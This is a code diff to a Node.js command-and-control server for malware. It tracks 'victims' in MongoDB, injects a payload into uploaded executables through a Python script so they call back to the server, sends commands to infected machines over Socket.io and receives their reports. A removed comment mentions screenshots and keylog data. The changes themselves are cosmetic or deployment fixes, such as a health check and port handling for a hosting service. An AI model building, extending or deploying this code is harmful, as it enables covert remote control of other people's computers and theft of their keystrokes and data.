@@ -11,7 +11,7 @@ const fs = require('fs');
 const app = express();
 const server = http.createServer(app);
 const io = new Server(server, {
-  cors: { origin: "*" } // Allow Netlify frontend
+  cors: { origin: "*" } 
 });
 
 // MongoDB Connection
@@ -28,7 +28,7 @@ const VictimSchema = new mongoose.Schema({
   ip: String,
   lastSeen: { type: Date, default: Date.now },
   status: { type: String, default: 'Active' },
-  commands: [{ type: String }] // Pinned commands
+  commands: [{ type: String }]
 });
 const Victim = mongoose.model('Victim', VictimSchema);
 
@@ -50,8 +50,10 @@ app.post('/upload', upload.single('file'), async (req, res) => {
   
   const payloadPath = path.join(__dirname, 'payloads', `${Date.now()}_injected.exe`);
   
-  // Call Python script to inject payload
-  exec(`python3 ${path.join(__dirname, 'inject_payload.py')} ${req.file.path} ${process.env.SOCKET_IO_URL || 'ws://localhost:3000'} ${payloadPath}`, (error, stdout, stderr) => {
+  // Use the SOCKET_IO_URL from environment variables
+  const targetUrl = process.env.SOCKET_IO_URL || 'ws://localhost:3000';
+
+  exec(`python3 ${path.join(__dirname, 'inject_payload.py')} ${req.file.path} ${targetUrl} ${payloadPath}`, (error, stdout, stderr) => {
     if (error) {
       console.error(`Injection error: ${error.message}`);
       return res.status(500).send('Injection failed');
@@ -75,9 +77,13 @@ app.post('/commands/:id', async (req, res) => {
   const victim = await Victim.findById(id);
   if (!victim) return res.status(404).send('Victim not found');
 
-  // Emit to specific client
   io.to(victim.socketId).emit('receive-command', command);
   res.json({ success: true });
+});
+
+// Health check for Render/Netlify integration
+app.get('/health', (req, res) => {
+  res.json({ status: 'ok' });
 });
 
 // Socket.io Handling
@@ -102,7 +108,7 @@ io.on('connection', (socket) => {
     }
     
     socket.join(socket.id);
-    io.emit('update-victims'); // Notify dashboard
+    io.emit('update-victims'); 
   });
 
   socket.on('disconnect', async () => {
@@ -116,11 +122,9 @@ io.on('connection', (socket) => {
 
   socket.on('victim-report', (data) => {
     console.log(`Report from ${socket.id}:`, data);
-    // Handle screenshots, keylog data, etc.
   });
 });
 
-// THIS IS THE FIX: Listen on the PORT Render provides (e.g., 10000)
 const PORT = process.env.PORT || 3000;
 server.listen(PORT, () => {
   console.log(`Server running on port ${PORT}`);
